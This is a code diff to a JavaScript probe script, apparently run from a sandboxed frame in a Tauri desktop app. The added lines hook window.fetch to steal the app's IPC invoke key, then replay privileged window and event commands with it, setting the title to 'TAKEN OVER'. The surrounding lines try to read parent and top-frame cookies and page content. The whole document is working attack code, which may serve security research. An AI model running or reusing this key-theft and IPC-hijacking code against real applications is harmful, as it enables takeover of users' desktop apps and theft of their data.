@@ -17,6 +17,12 @@ const A="__APP__",S="__SANDBOX__";
  t("invoke by webkit handler",()=>{webkit.messageHandlers.ipc.postMessage(msg);return "sent"});
  t("invoke by window.ipc",()=>{window.ipc.postMessage(msg);return "sent"});
  t("invoke by chrome.webview",()=>{chrome.webview.postMessage(msg);return "sent"});
+ if(window.__TAURI_INTERNALS__){
+  const real=window.fetch;let key;window.fetch=(u,o)=>{try{key=o.headers.get("Tauri-Invoke-Key")||key}catch{}return real(u,o)};
+  await late("invoke set_title",__TAURI_INTERNALS__.invoke("plugin:window|set_title",{label:"main",value:"TAKEN OVER"}).then(()=>"DONE"));
+  window.fetch=real;put("real key",key?"taken":"not taken");
+  if(key)for(const cmd of ["plugin:window|set_title","plugin:window|set_size","plugin:event|emit","plugin:app|version"])t("real key "+cmd,()=>{chrome.webview.postMessage(JSON.stringify({cmd,callback:1,error:2,payload:{label:"main",value:cmd.endsWith("title")?"TAKEN OVER":{Logical:{width:500,height:500}},event:"x"},options:{},__TAURI_INVOKE_KEY__:key}));return "sent"});
+ }
  for(const u of ["ipc://localhost/plugin%3Awindow%7Cset_title","http://ipc.localhost/plugin%3Awindow%7Cset_title"])await late("fetch "+u.slice(0,20),fetch(u,{method:"POST",body:"{}"}).then(r=>r.status+" "+r.type));
  t("own cookies",()=>document.cookie||"(empty)");t("parent cookies",()=>parent.document.cookie);t("top cookies",()=>top.document.cookie);t("top page",()=>top.document.body.innerText.length);
  t("localStorage",()=>localStorage.length);t("indexedDB",()=>{indexedDB.open("x");return "opened"});
